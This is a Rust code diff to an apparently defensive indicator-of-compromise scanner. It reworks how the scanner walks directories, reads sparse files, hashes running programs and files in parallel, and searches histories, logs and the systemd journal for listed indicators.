+            let (upto, next) = self.0.iter().rposition(|c| *c == b'\n').map_or((BLOCK, BLOCK - 2 * LONGEST), |i| (i + 1, i + 1));
+            each(&self.0[..upto]);
+            self.0.drain(..next);
         }
-        // of a line longer than a block the end is seen again with the next one, so that nothing falls
-        // between the two
-        let (upto, next) = b.iter().rposition(|c| *c == b'\n').map_or((b.len(), b.len() - 2 * LONGEST), |i| (i + 1, i + 1));
-        if !each(&b[..upto]) {
-            return Ok(());
+    }
+
+    fn end(self, each: &mut dyn FnMut(&[u8])) {
+        if !self.0.is_empty() {
+            each(&self.0);
         }
-        b.drain(..next);
     }
 }
 
-/// `work` on every item, on as many threads as the machine has processors, four at most: reading many
-/// small files is waiting for the disk most of the time.
-fn side_by_side<T: Sync>(items: &[T], work: &(dyn Fn(&T, &mut Vec<Match>) + Sync)) -> Vec<Match> {
+/// The rest of a file up to `end`, without its holes: login records can have hundreds of gigabytes of them, and
+/// a log that was cut while its program wrote on starts with one. One zero byte stands for each.
+struct Dense {
+    f: std::fs::File,
+    at: u64,
+    /// Where the bytes end that are known to be there.
+    known: u64,
+    end: u64,
+}
+
+impl Read for Dense {
+    fn read(&mut self, b: &mut [u8]) -> io::Result<usize> {
+        use std::os::fd::AsRawFd;
+        use std::os::unix::fs::FileExt;
+        if self.at >= self.end || b.is_empty() {
+            return Ok(0);
+        }
+        if self.at >= self.known {
+            // SAFETY: an open file and integers; the reads below don't use the position this sets.
+            let seek = |at: u64, to: libc::c_int| unsafe { libc::lseek(self.f.as_raw_fd(), at as libc::off_t, to) };
+            let from = seek(self.at, libc::SEEK_DATA);
+            if from < 0 && io::Error::last_os_error().raw_os_error() == Some(libc::ENXIO) {
+                return Ok(0);
+            }
+            // (a file system that knows of no holes says so with an error)
+            let to = if from < 0 { -1 } else { seek(from as u64, libc::SEEK_HOLE) };
+            let hole = from > self.at as i64;
+            (self.at, self.known) = if to > from { (from as u64, to as u64) } else { (self.at, self.end) };
+            if hole {
+                b[0] = 0;
+                return Ok(1);
+            }
+        }
+        let n = (b.len() as u64).min(self.known.min(self.end).saturating_sub(self.at)) as usize;
+        let n = self.f.read_at(&mut b[..n], self.at)?;
+        self.at += n as u64;
+        Ok(n)
+    }
+}
+
+/// Fill `b` from `r` as far as that goes; how much it was.
+fn fill(r: &mut impl Read, b: &mut [u8]) -> io::Result<usize> {
+    let mut n = 0;
+    while n < b.len() {
+        match r.read(&mut b[n..]) {
+            Ok(0) => break,
+            Ok(k) => n += k,
+            Err(e) if e.kind() == io::ErrorKind::Interrupted => {}
+            Err(e) => return Err(e),
+        }
+    }
+    Ok(n)
+}
+
+/// Whether the start of a file reads like text, whatever its first bytes are, and the zeros in it aside: a
+/// script can start with the letters of an archive to be passed over, and a log with a hole.
+fn reads_like_text(head: &[u8]) -> bool {
+    let head: Vec<u8> = b"x".iter().chain(head.iter().take(LONGEST)).copied().filter(|b| *b != 0).collect();
+    super::file::magic(&head) != "data"
+}
+
+/// Whether a file with this start is a program, an archive, a picture or the like, and isn't read for text.
+fn no_text(head: &[u8]) -> bool {
+    let start = &head[..head.len().min(LONGEST)];
+    start.contains(&0) && !matches!(super::file::magic(start), "text" | "data" | "empty" | "script") && !reads_like_text(head)
+}
+
+/// What one reader found, and its room for a file.
+#[derive(Default)]
+struct Finds {
+    matches: Vec<Match>,
+    /// How many texts it read, and the searches like this one in them.
+    texts: usize,
+    searches: usize,
+    room: Vec<u8>,
+}
+
+/// `work` on every item, by several [`READERS`].
+fn side_by_side<T: Sync>(items: &[T], work: &(dyn Fn(&T, &mut Finds) + Sync)) -> Finds {
     let next = AtomicUsize::new(0);
     let run = || {
-        let mut out = Vec::new();
+        let mut out = Finds::default();
         while let Some(i) = items.get(next.fetch_add(1, Ordering::Relaxed)) {
             work(i, &mut out);
         }
         out
     };
-    let threads = std::thread::available_parallelism().map_or(1, usize::from).min(4).min(items.len());
-    if threads < 2 {
-        return run();
-    }
     std::thread::scope(|s| {
-        let v: Vec<_> = (0..threads).map(|_| s.spawn(run)).collect();
-        v.into_iter().flat_map(|t| t.join().unwrap_or_default()).collect()
+        let others: Vec<_> = (1..READERS.min(items.len())).map(|_| s.spawn(run)).collect();
+        let mut all = run();
+        for t in others {
+            let f = t.join().unwrap_or_else(|e| std::panic::resume_unwind(e));
+            all.matches.extend(f.matches);
+            all.texts += f.texts;
+            all.searches += f.searches;
+        }
+        all
     })
 }
 
@@ -1010,38 +1429,119 @@ fn above_this() -> Vec<i32> {
     v
 }
 
+/// One text as it is looked through, block by block.
+struct Lines<'s> {
+    search: &'s Search<'s>,
+    /// It is one of the system's logs, a history, or a history in a database's language.
+    log: bool,
+    history: bool,
+    sql: bool,
+    line: usize,
+    searches: usize,
+    /// The first line with each indicator, how many there are, and what stands in the first.
+    here: BTreeMap<&'s Indicator, (usize, usize, String)>,
+}
+
+impl<'s> Lines<'s> {
+    fn new(search: &'s Search<'s>, place: &Place, p: &Path) -> Lines<'s> {
+        let name = p.file_name().unwrap_or_default().as_bytes();
+        let history = name.windows(4).any(|w| w == b"hist") && search.homes.iter().any(|h| p.starts_with(h));
+        let sql = history && [&b".mysql"[..], b".maria", b".psql", b".redis"].iter().any(|k| name.starts_with(k));
+        Lines { search, log: place.look == Look::Logs, history, sql, line: 0, searches: 0, here: BTreeMap::new() }
+    }
+
+    fn block(&mut self, b: &[u8]) {
+        let from = self.line;
+        // (in pieces that a byte can count, which a processor does many at a time)
+        self.line += b.chunks(255).map(|c| usize::from(c.iter().map(|c| u8::from(*c == b'\n')).sum::<u8>())).sum::<usize>();
+        if !self.search.texts.may_be_in(b) {
+            return;
+        }
+        let t = String::from_utf8_lossy(b);
+        if !self.history {
+            for (k, l) in t.lines().enumerate() {
+                if self.log && logged_search(l) {
+                    self.searches += 1;
+                } else {
+                    self.one(from + k + 1, l);
+                }
+            }
+            return;
+        }
+        // (a database's console writes its spaces as \040)
+        let t = if self.sql { t.replace("\\040", " ").into() } else { t };
+        let lines: Vec<&str> = t.lines().collect();
+        let (mut k, mut fuel) = (0, 4 * lines.len());
+        while let Some(l) = lines.get(k) {
+            let skip = own_search(&lines[k..], &self.search.list, &mut fuel);
+            if skip > 0 {
+                self.searches += 1;
+                k += skip;
+                continue;
+            }
+            k += 1;
+            self.one(from + k, l);
+        }
+    }
+
+    fn one(&mut self, at: usize, l: &str) {
+        if self.search.texts.may_be_in(l.as_bytes()) {
+            let l = without_colours(l.trim_start_matches('\0'));
+            for i in self.search.texts.in_line(&l) {
+                self.here.entry(i).or_insert_with(|| (at, 0, told(&l, self.sql))).1 += 1;
+            }
+        }
+    }
+
+    fn end(self, p: &Path, f: &mut Vec<Match>) -> usize {
+        // a log names what others tried; a configuration, a history or a job is this machine's own doing
+        let level = if self.log { Level::Review } else { Level::Alert };
+        f.extend(self.here.into_iter().map(|(i, (at, n, l))| found(i, format!("{}:{at}", shown(self.search.root, p)), &several(n, "lines, the first", &l), level)));
+        self.searches
+    }
+}
+
+/// How the journal is asked: every entry in full (-a), as one with a control character in it is "[26B blob
+/// data]" otherwise, which hides what it says.
+const JOURNAL: &[&str] = &["journalctl", "-q", "--no-pager", "-a", "-r", "-o", "short-iso"];
+
 /// One search: what is looked for, where, and what had to be left out.
 struct Search<'a> {
     root: &'a Root,
     sums: HashMap<&'a str, &'a Indicator>,
     which: hash::Which,
+    /// By the name in lower case.
+    names: HashMap<String, &'a Indicator>,
     texts: Texts,
     homes: Vec<PathBuf>,
+    places: Vec<Place>,
+    /// The list itself, and as text.
+    source: &'a [u8],
+    list: String,
+    /// What this program reads from and writes to: the list and the answer.
+    own: HashSet<(u64, u64)>,
+    /// What came of the programs that run, so that none is read twice.
+    ran: HashMap<(u64, u64), Vec<&'a Indicator>>,
     missed: Mutex<Missed>,
 }
 
-impl Search<'_> {
+impl<'a> Search<'a> {
     fn missed(&self) -> std::sync::MutexGuard<'_, Missed> {
         self.missed.lock().unwrap_or_else(|e| e.into_inner())
     }
 
-    /// The indicators whose checksum the file at `p` has.
-    fn known(&self, p: &Path) -> io::Result<Vec<&Indicator>> {
-        let h = hash::sums_of(&mut hash::open_quietly(p)?, FILE_MAX, self.which, |_| Ok(()))?;
-        Ok([&h.md5, &h.sha1, &h.sha256].into_iter().filter_map(|v| self.sums.get(v.as_str()).copied()).collect())
-    }
-
-    /// The homes' share of what one place has: each a part of it.
-    fn part(&self) -> usize {
-        self.homes.len().div_ceil(4).max(1)
+    /// The indicators that are one of these checksums.
+    fn known(&self, h: &hash::Sums) -> Vec<&'a Indicator> {
+        [&h.md5, &h.sha1, &h.sha256].into_iter().filter_map(|v| self.sums.get(v.as_str()).copied()).collect()
     }
 
     /// The programs that run: their command lines, and the programs themselves through /proc/PID/exe, so
     /// that a deleted file is read as well.
-    fn running(&self, s: &mut Sweep) {
+    fn running(&self, s: &mut Sweep) -> HashMap<(u64, u64), Vec<&'a Indicator>> {
         let mine = above_this();
-        let mut done: HashMap<(u64, u64), Vec<&Indicator>> = HashMap::new();
         let pids = crate::sys::proc::pids();
+        // each program once, whoever runs it
+        let mut programs: HashMap<(u64, u64), Vec<(i32, PathBuf)>> = HashMap::new();
         for pid in &pids {
             let cmd = if mine.contains(pid) { String::new() } else { crate::sys::proc::command_line(pid) };
             for i in self.texts.in_line(&cmd) {
@@ -1051,18 +1551,31 @@ impl Search<'_> {
                 continue;
             }
             let p = PathBuf::from(format!("/proc/{pid}/exe"));
-            let r = std::fs::metadata(&p).and_then(|m| {
-                if let std::collections::hash_map::Entry::Vacant(v) = done.entry((m.dev(), m.ino())) {
-                    v.insert(self.known(&p)?);
-                }
-                Ok((m.dev(), m.ino()))
-            });
-            match r {
-                Ok(id) => s.matches.extend(done[&id].iter().map(|i| found(i, format!("process {pid}"), &format!("runs {}", std::fs::read_link(&p).map(|l| shown(self.root, &l)).unwrap_or_default()), Level::Alert))),
+            match std::fs::metadata(&p) {
+                Ok(m) => programs.entry((m.dev(), m.ino())).or_default().push((*pid, p)),
                 // a thread of the kernel has no program (not found)
                 Err(e) => self.missed().unread(format!("the program of process {pid}"), &e),
             }
         }
+        let programs: Vec<_> = programs.into_iter().collect();
+        let done: Mutex<HashMap<(u64, u64), Vec<&Indicator>>> = Mutex::default();
+        let read = |p: &Path| hash::sums_of(&mut hash::open_quietly(p)?, FILE_MAX, self.which, |_| Ok(()));
+        let f = side_by_side(&programs, &|(id, who), f| {
+            // (the first of them can have ended meanwhile)
+            let mut why = None;
+            match (who.iter().find_map(|(_, p)| read(p).map_err(|e| why = Some(e)).ok()), why) {
+                (Some(h), _) => {
+                    let v = self.known(&h);
+                    for ((pid, p), i) in who.iter().flat_map(|w| v.iter().map(move |i| (w, i))) {
+                        f.matches.push(found(i, format!("process {pid}"), &format!("runs {}", std::fs::read_link(p).map(|l| shown(self.root, &l)).unwrap_or_default()), Level::Alert));
+                    }
+                    done.lock().unwrap_or_else(|e| e.into_inner()).insert(*id, v);
+                }
+                (None, Some(e)) => self.missed().unread(format!("the program of process {}", who[0].0), &e),
+                _ => {}
+            }
+        });
+        s.matches.extend(f.matches);
         s.looked.push(("running programs".into(), pids.len(), String::new()));
         if self.texts.nets() {
             let socks = crate::sys::net::sockets(false);
@@ -1081,165 +1594,303 @@ impl Search<'_> {
                 s.matches.push(found(i, p.clone(), "a destination the egress monitor has seen: Network › Egress says when and by what", Level::Alert));
             }
         }
+        done.into_inner().unwrap_or_else(|e| e.into_inner())
     }
 
-    /// The files: whether the paths are there, their names, and their checksums.
-    fn files(&self, s: &mut Sweep) {
-        for i in self.texts.list.iter().filter(|i| i.kind == Kind::Path && self.root.exists(&i.value)) {
-            s.matches.push(found(i, i.value.clone(), "this path is here", Level::Alert));
+    /// Whether another place has what is at `p`: one that is searched for text, if that is asked, or any. The
+    /// directories above a place count too, as the rest of what is in them isn't searched either.
+    fn covered(&self, p: &Path, text: bool) -> bool {
+        self.places.iter().filter(|x| x.look != Look::Top).any(|x| p.starts_with(&x.dir) && (!text || matches!(x.look, Look::Both | Look::Logs)) || x.dir.starts_with(p))
+    }
+
+    /// What a link in a place leads to, where that has to be looked at with the place, for its `text` or for
+    /// the rest: not what has a place of its own, nor the headers that a kernel's modules link to, nor a
+    /// directory where nothing `below` counts. Where anybody can make links only what stays in the home or the
+    /// directory is followed: whose files the others are, the link's owner has no say in.
+    fn through(&self, place: &Place, link: &Path, text: bool, below: bool) -> Option<(PathBuf, std::fs::Metadata)> {
+        let to = std::fs::read_link(link).ok()?;
+        // most lead to a neighbour, which its name says already
+        let mut near = link.parent()?.to_path_buf();
+        for c in to.components() {
+            match c {
+                std::path::Component::RootDir => near = "/".into(),
+                std::path::Component::ParentDir => { near.pop(); }
+                std::path::Component::Normal(n) => near.push(n),
+                _ => {}
+            }
         }
-        let names: HashMap<String, &Indicator> = self.texts.list.iter().filter(|i| i.kind == Kind::Name).map(|i| (i.value.to_ascii_lowercase(), i)).collect();
-        if self.sums.is_empty() && names.is_empty() {
-            return;
+        if near != self.root.0 && self.covered(&near, text) {
+            return None;
         }
-        let mut n = 0;
-        let mut seen = HashSet::new();
-        // the system's own first, and what lies right in /home last
-        let homes = self.homes.iter().map(|h| (h.clone(), self.part()));
-        for (dir, part) in PLACES.iter().map(|p| (self.root.p(p), 1)).chain(homes).chain([(self.root.p("/home"), 1)]) {
-            let place = Place::new(self.root, dir, part);
-            let files = place.files(self.root, &mut seen, &mut self.missed(), &mut |p| {
-                n += 1;
-                if let Some(i) = p.file_name().and_then(|f| f.to_str()).and_then(|f| names.get(&f.to_ascii_lowercase())) {
-                    s.matches.push(found(i, shown(self.root, p), "a file with this name", Level::Review));
+        let at = real(self.root, link).filter(|p| !p.starts_with(self.root.p("/usr/src")) && !self.covered(p, text))?;
+        let m = std::fs::symlink_metadata(&at).ok().filter(|m| m.is_file() || below && m.is_dir())?;
+        if place.within.as_ref().is_some_and(|w| !at.starts_with(w)) {
+            if !self.covered(&at, false) {
+                Missed::one(&mut self.missed().links, || shown(self.root, link));
+            }
+            return None;
+        }
+        Some((at, m))
+    }
+
+    /// The files of a place that have to be read, those with nothing in them left out; None when it isn't there
+    /// or another place had it. `each` sees every name. Of what is left out it is what lies deepest. A file with
+    /// several names is in the list once, and so is a directory that two places have (`seen`).
+    fn walk(&self, place: &Place, seen: &mut HashSet<(u64, u64)>, each: &mut dyn FnMut(&Path)) -> Option<Vec<Entry>> {
+        use std::os::unix::fs::DirEntryExt;
+        // the names' own length counts too: a path can have 4096 bytes
+        const LENGTH: usize = 256;
+        let (sums, text) = (!self.sums.is_empty() && place.look != Look::Logs, !self.texts.list.is_empty());
+        // (a home's text is right in it)
+        let below = match place.look { Look::Top => false, Look::Home => self.programs(), _ => true };
+        let (mut out, mut n, mut held, mut had) = (Vec::new(), 0, 0, false);
+        let mut todo = VecDeque::from([place.dir.clone()]);
+        'walk: while let Some(dir) = todo.pop_front() {
+            let list = std::fs::symlink_metadata(&dir).and_then(|m| {
+                // (one that leads nowhere hides nothing)
+                if m.is_symlink() && dir.exists() {
+                    self.missed().cut.push(format!("{}: a link that isn't followed", shown(self.root, &dir)));
                 }
+                if m.is_dir() && seen.insert((m.dev(), m.ino())) { std::fs::read_dir(&dir).map(Some) } else { Ok(None) }
             });
-            if self.sums.is_empty() {
-                continue;
-            }
-            s.matches.extend(side_by_side(&files, &|(len, p), out| {
-                let r = if *len > FILE_MAX {
-                    Err(io::Error::other(format!("larger than {}", fmt_bytes(FILE_MAX))))
-                } else if place.spend(*len) {
-                    self.known(p)
-                } else {
-                    return;
-                };
-                match r {
-                    Ok(v) => out.extend(v.into_iter().map(|i| found(i, shown(self.root, p), "a file with this checksum", Level::Alert))),
-                    Err(e) => self.missed().unread(shown(self.root, p), &e),
-                }
-            }));
-            place.close(self.root, &mut self.missed());
-        }
-        s.looked.push(("files".into(), n, String::new()));
-    }
-
-    /// The text of configurations, start-up entries, histories and logs. `source` is the list itself.
-    fn text(&self, source: &[u8], s: &mut Sweep) {
-        // what this program reads from and writes to is the list and the answer
-        let own: HashSet<(u64, u64)> = (0..3).filter_map(|fd| std::fs::metadata(format!("/proc/self/fd/{fd}")).ok()).filter(|m| m.is_file()).map(|m| (m.dev(), m.ino())).collect();
-        let (count, searches) = (AtomicUsize::new(0), AtomicUsize::new(0));
-        let mut seen = HashSet::new();
-        let homes = self.homes.iter().flat_map(|h| HOME_TEXTS.iter().map(move |d| (h.join(d), false)).chain([(h.clone(), true)])).map(|(d, home)| (d, self.part(), home));
-        for (dir, part, home) in TEXTS.iter().map(|p| (self.root.p(p), 1, false)).chain(homes) {
-            let place = Place::new(self.root, dir, part);
-            // of a home itself only the hidden files that are right in it
-            let files = if home { place.hidden(self.root, &mut self.missed()) } else { place.files(self.root, &mut seen, &mut self.missed(), &mut |_| ()) };
-            s.matches.extend(side_by_side(&files, &|(_, p), out| match self.read(&place, p, &own, source, out) {
-                Ok(Some(n)) => {
-                    count.fetch_add(1, Ordering::Relaxed);
-                    searches.fetch_add(n, Ordering::Relaxed);
-                }
-                Ok(None) => {}
-                Err(e) => self.missed().unread(shown(self.root, p), &e),
-            }));
-            place.close(self.root, &mut self.missed());
-        }
-        let own = searches.into_inner();
-        let note = if own > 0 { format!("; earlier searches like this one, in histories and logs, aren't finds: {own}") } else { String::new() };
-        s.looked.push(("configurations, start-up entries, histories, logs".into(), count.into_inner(), format!("compressed logs aren't read{note}")));
-    }
-
-    /// The finds in one text file, and how many searches like this one it has; None for a program, and for
-    /// a file that is this program's `own`.
-    fn read(&self, place: &Place, p: &Path, own: &HashSet<(u64, u64)>, source: &[u8], out: &mut Vec<Match>) -> io::Result<Option<usize>> {
-        let mut f = hash::open_quietly(p)?;
-        let m = f.metadata()?;
-        // a program: its start tells, without reading the rest
-        let mut head = Vec::new();
-        f.by_ref().take(4096).read_to_end(&mut head)?;
-        if head.contains(&0) || own.contains(&(m.dev(), m.ino())) {
-            return Ok(None);
-        }
-        // the list, or a copy of it
-        if !source.is_empty() && m.len() == source.len() as u64 {
-            f.by_ref().take(m.len()).read_to_end(&mut head)?;
-            if head == source {
-                return Ok(None);
-            }
-        }
-        let path = shown(self.root, p);
-        let name = p.file_name().unwrap_or_default().as_bytes();
-        let history = name.windows(4).any(|w| w == b"hist") && self.homes.iter().any(|h| p.starts_with(h));
-        let sql = history && [&b".mysql"[..], b".maria", b".psql", b".redis"].iter().any(|k| name.starts_with(k));
-        let the_list = String::from_utf8_lossy(source);
-        let (mut line, mut searches) = (0, 0);
-        // the first line with each, how many there are, and what stands in the first
-        let mut here: BTreeMap<&Indicator, (usize, usize, String)> = BTreeMap::new();
-        blocks(&mut io::Cursor::new(head).chain(f), &mut |b| {
-            if !place.spend(b.len() as u64) {
-                return false;
-            }
-            let from = line;
-            line += b.iter().filter(|c| **c == b'\n').count();
-            if !self.texts.may_be_in(b) {
-                return true;
-            }
-            let t = String::from_utf8_lossy(b);
-            // (a database's console writes its spaces as \040)
-            let t = if sql { t.replace("\\040", " ").into() } else { t };
-            let lines: Vec<&str> = t.lines().collect();
-            let (mut k, mut fuel) = (0, 4 * lines.len());
-            while let Some(l) = lines.get(k) {
-                let skip = if history { own_search(&lines[k..], &the_list, &mut fuel) } else { usize::from(place.log && logged_search(l)) };
-                if skip > 0 {
-                    searches += 1;
-                    k += skip;
+            let list = match list {
+                Ok(Some(l)) => l,
+                Ok(None) => continue,
+                Err(e) => {
+                    self.missed().unread(shown(self.root, &dir), &e);
                     continue;
                 }
-                k += 1;
-                if self.texts.may_be_in(l.as_bytes()) {
-                    for i in self.texts.in_line(l) {
-                        here.entry(i).or_insert_with(|| (from + k, 0, told(l, sql))).1 += 1;
+            };
+            had = true;
+            // in the order of their inodes, which is about that on the disk
+            let mut list: Vec<_> = list.take(place.names - n + 1).collect();
+            list.sort_by_key(|e| e.as_ref().map_or(0, DirEntryExt::ino));
+            for e in list {
+                if n >= place.names || held >= LENGTH * place.names {
+                    self.missed().cut.push(format!("{}: only the first {n} names", shown(self.root, &place.dir)));
+                    break 'walk;
+                }
+                n += 1;
+                let (p, t) = match e.and_then(|e| Ok((e.path(), e.file_type()?))) {
+                    Ok(x) => x,
+                    Err(e) => {
+                        self.missed().unread(format!("something in {}", shown(self.root, &dir)), &e);
+                        continue;
                     }
+                };
+                held += p.as_os_str().len();
+                if t.is_dir() {
+                    if below {
+                        todo.push_back(p);
+                    }
+                    continue;
+                }
+                if !t.is_file() && !t.is_symlink() {
+                    continue;
+                }
+                each(&p);
+                let text = text && place.has_text(&p);
+                let (p, m) = if t.is_symlink() {
+                    // (nothing is asked of what is behind it: a home's other files, for a text)
+                    if !text && (!self.programs() || place.look == Look::Logs) {
+                        continue;
+                    }
+                    match self.through(place, &p, text, below) {
+                        Some((at, m)) if m.is_dir() => {
+                            todo.push_back(at);
+                            continue;
+                        }
+                        Some((at, m)) => {
+                            each(&at);
+                            (at, m)
+                        }
+                        None => continue,
+                    }
+                } else if sums || text {
+                    match std::fs::symlink_metadata(&p) {
+                        Ok(m) => (p, m),
+                        Err(e) => {
+                            self.missed().unread(shown(self.root, &p), &e);
+                            continue;
+                        }
+                    }
+                } else {
+                    continue;
+                };
+                let id = (m.dev(), m.ino());
+                if (sums || text) && m.is_file() && m.len() > 0 && (m.nlink() < 2 && !t.is_symlink() || seen.insert(id)) {
+                    out.push(Entry { len: m.len(), id, path: p, text });
                 }
             }
-            true
-        })?;
-        // a log names what others tried; a configuration, a history or a job is this machine's own doing
-        let level = if place.log { Level::Review } else { Level::Alert };
-        out.extend(here.into_iter().map(|(i, (at, n, l))| found(i, format!("{path}:{at}"), &several(n, "lines, the first", &l), level)));
-        Ok(Some(searches))
+        }
+        // in the order on the disk, but the large ones first, so that nobody waits for the last of them; where
+        // the share doesn't do for all, the smallest first, so that a few large ones don't use it up
+        if out.iter().map(|e| e.len).fold(0, u64::saturating_add) <= place.most {
+            out.sort_by_key(|e| (e.len < TEXT_MAX, e.id));
+        } else {
+            out.sort_by_key(|e| e.len);
+        }
+        had.then_some(out)
+    }
+
+    /// Names or checksums are looked for.
+    fn programs(&self) -> bool {
+        !self.names.is_empty() || !self.sums.is_empty()
+    }
+
+    /// The files of every place: `name` says what is found by a name.
+    fn files(&self, s: &mut Sweep, name: &dyn Fn(&Indicator, String) -> Match) {
+        let (mut n, mut texts, mut searches) = (0, 0, 0);
+        let mut seen = HashSet::new();
+        let (mut for_programs, mut for_text): (Vec<&str>, Vec<&str>) = (Vec::new(), Vec::new());
+        for place in &self.places {
+            let programs = self.programs() && place.look != Look::Logs;
+            let text = !self.texts.list.is_empty() && !matches!(place.look, Look::Programs | Look::Top);
+            if !programs && !text {
+                continue;
+            }
+            let files = self.walk(place, &mut seen, &mut |p| {
+                n += usize::from(programs);
+                if let Some(i) = p.file_name().and_then(|f| f.to_str()).and_then(|f| self.names.get(&f.to_ascii_lowercase())) {
+                    s.matches.push(name(i, shown(self.root, p)));
+                }
+            });
+            let Some(files) = files else { continue };
+            for (on, v) in [(programs, &mut for_programs), (text, &mut for_text)] {
+                if on && !v.contains(&place.name) {
+                    v.push(place.name);
+                }
+            }
+            let f = side_by_side(&files, &|e, f| {
+                if let Err(err) = self.look(place, e, f) {
+                    self.missed().unread(shown(self.root, &e.path), &err);
+                }
+            });
+            s.matches.extend(f.matches);
+            texts += f.texts;
+            searches += f.searches;
+            let over = place.over.load(Ordering::Relaxed);
+            if over > 0 {
+                self.missed().cut.push(format!("{}: {over} file{}, past the {} read there", shown(self.root, &place.dir), if over == 1 { "" } else { "s" }, fmt_bytes(place.most)));
+            }
+        }
+        // (/usr/lib/modules is in /usr/lib)
+        let in_these = |v: &[&str]| format!("in {}", v.iter().filter(|p| !v.iter().any(|o| p.strip_prefix(o).is_some_and(|r| r.starts_with('/')))).copied().collect::<Vec<_>>().join(", "));
+        if self.programs() {
+            s.looked.push(("files".into(), n, in_these(&for_programs)));
+        }
+        if !self.texts.list.is_empty() {
+            let note = if searches > 0 { format!("; earlier searches like this one, in histories and logs, aren't finds: {searches}") } else { String::new() };
+            s.looked.push(("configurations, start-up entries, histories, logs".into(), texts, format!("{}; compressed logs aren't read{note}", in_these(&for_text).replace(HOMES, "the hidden files of the homes"))));
+        }
+    }
+
+    /// One file: its checksums, and what its text has, in one reading. A program isn't read for its text.
+    fn look(&self, place: &Place, e: &Entry, f: &mut Finds) -> io::Result<()> {
+        let Finds { matches, texts, searches, room } = f;
+        let mut text = e.text && !self.own.contains(&e.id);
+        let mut sums = !self.sums.is_empty() && place.look != Look::Logs;
+        let mut hit = |v: &[&Indicator]| matches.extend(v.iter().map(|i| found(i, shown(self.root, &e.path), "a file with this checksum", Level::Alert)));
+        if sums && let Some(v) = self.ran.get(&e.id) {
+            hit(v);
+            sums = false;
+        }
+        if sums && e.len > FILE_MAX {
+            return Err(io::Error::other(format!("larger than {}", fmt_bytes(FILE_MAX))));
+        }
+        if !text && !sums || sums && !place.spend(e.len) {
+            return Ok(());
+        }
+        let mut file = hash::open_quietly(&e.path)?;
+        room.resize(e.len.min(PIECE as u64) as usize, 0);
+        let n = fill(&mut file, room)?;
+        room.truncate(n);
+        let mut whole = n < PIECE || n as u64 == e.len;
+        if text && no_text(room) {
+            text = false;
+        }
+        if text && !whole && e.len > TEXT_MAX && place.look != Look::Logs {
+            text = false;
+            if reads_like_text(room) {
+                Missed::one(&mut self.missed().long, || shown(self.root, &e.path));
+            }
+        }
+        // the list, or a copy of it
+        if text && !room.is_empty() && e.len == self.source.len() as u64 && self.source.starts_with(room) {
+            file.by_ref().take(e.len - n as u64).read_to_end(room)?;
+            whole = true;
+            text = room != self.source;
+        }
+        if !text && !sums || whole && !sums && !place.spend(room.len() as u64) {
+            return Ok(());
+        }
+        let which = if sums { self.which } else { [false; 3] };
+        let mut lines = text.then(|| Lines::new(self, place, &e.path));
+        *texts += usize::from(text);
+        let sum = if whole {
+            if let Some(l) = &mut lines {
+                l.block(room);
+            }
+            if sums { hash::sums_of(&mut &room[..], u64::MAX, which, |_| Ok(()))? } else { hash::Sums::default() }
+        } else {
+            // a checksum is that of the holes too
+            let at = n as u64;
+            let mut rest: Box<dyn Read> = if sums { Box::new(file.take(e.len - at)) } else { Box::new(Dense { f: file, at, known: 0, end: e.len }) };
+            let (mut blocks, mut past) = (Blocks::default(), false);
+            let r = hash::sums_of(&mut (&room[..]).chain(&mut rest), u64::MAX, which, |b| {
+                if let Some(l) = &mut lines {
+                    past = !sums && !place.spend(b.len() as u64);
+                    if past {
+                        return Err(io::Error::other("past its share"));
+                    }
+                    blocks.add(b, &mut |b| l.block(b));
+                }
+                Ok(())
+            });
+            if let Some(l) = &mut lines {
+                blocks.end(&mut |b| l.block(b));
+            }
+            // (what it had until then counts)
+            if past { hash::Sums::default() } else { r? }
+        };
+        hit(&self.known(&sum));
+        if let Some(l) = lines {
+            *searches += l.end(&e.path, matches);
+        }
+        Ok(())
     }
 
     /// The journal, the newest entries first, as far as ten minutes go.
     fn journal(&self, s: &mut Sweep) {
         use std::process::{Command, Stdio};
         let bin = crate::util::bin_path;
-        let run = Command::new(bin("timeout")).args(["600", &bin("journalctl"), "-q", "--no-pager", "-r", "-o", "short-iso"]).env("LC_ALL", "C.UTF-8").stdin(Stdio::null()).stdout(Stdio::piped()).stderr(Stdio::null()).spawn();
+        let run = Command::new(bin("timeout")).arg("600").arg(bin(JOURNAL[0])).args(&JOURNAL[1..]).env("LC_ALL", "C.UTF-8").stdin(Stdio::null()).stdout(Stdio::piped()).stderr(Stdio::null()).spawn();
         let mut run = match run {
             Ok(r) => r,
             Err(e) => return self.missed().cut.push(format!("the journal ({e})")),
         };
         let mut n = 0;
         let mut by: BTreeMap<&Indicator, (usize, String)> = BTreeMap::new();
-        let read = run.stdout.take().map_or(Ok(()), |mut out| {
-            blocks(&mut out, &mut |b| {
-                for l in b.split(|c| *c == b'\n').filter(|l| !l.is_empty()) {
-                    n += 1;
-                    if !self.texts.may_be_in(l) {
-                        continue;
-                    }
-                    let l = String::from_utf8_lossy(l);
-                    if !logged_search(&l) {
-                        for i in self.texts.in_line(&l) {
-                            by.entry(i).or_insert_with(|| (0, told(&l, false))).0 += 1;
-                        }
+        let mut entries = |b: &[u8]| {
+            for l in b.split(|c| *c == b'\n').filter(|l| !l.is_empty()) {
+                n += 1;
+                if !self.texts.may_be_in(l) {
+                    continue;
+                }
+                let l = String::from_utf8_lossy(l);
+                if !logged_search(&l) {
+                    let l = without_colours(&l);
+                    for i in self.texts.in_line(&l) {
+                        by.entry(i).or_insert_with(|| (0, told(&l, false))).0 += 1;
                     }
                 }
-                true
-            })
+            }
+        };
+        let read = run.stdout.take().map_or(Ok(()), |mut out| {
+            let mut blocks = Blocks::default();
+            let r = hash::sums_of(&mut out, u64::MAX, [false; 3], |b| { blocks.add(b, &mut entries); Ok(()) });
+            blocks.end(&mut entries);
+            r.map(|_| ())
         });
         // (124: timeout(1) stopped it)
         match (read, run.wait()) {
@@ -1252,33 +1903,78 @@ impl Search<'_> {
     }
 }
 
-/// Look for what is wanted, everywhere.
-pub fn sweep(ctx: &Ctx, mut want: Wanted) -> Sweep {
-    leave_installed(ctx, &mut want);
-    let list: Vec<Indicator> = want.list.into_iter().collect();
-    let mut s = Sweep { not_looked_for: want.ordinary.into_iter().collect(), ..Sweep::default() };
+/// Look for what is wanted, everywhere. What a package installed here is looked for like anything else, as a
+/// package can be the intruder's: it is a find to review, with the package's name. Only the texts aren't
+/// searched for it, where the package's own settings and logs name it.
+pub fn sweep(ctx: &Ctx, want: Wanted) -> Sweep {
+    let Wanted { list, mut ordinary, source } = want;
+    let mut s = Sweep { indicators: list.iter().cloned().collect(), ..Sweep::default() };
     if list.is_empty() {
+        s.not_looked_for = ordinary.into_iter().collect();
         return s;
     }
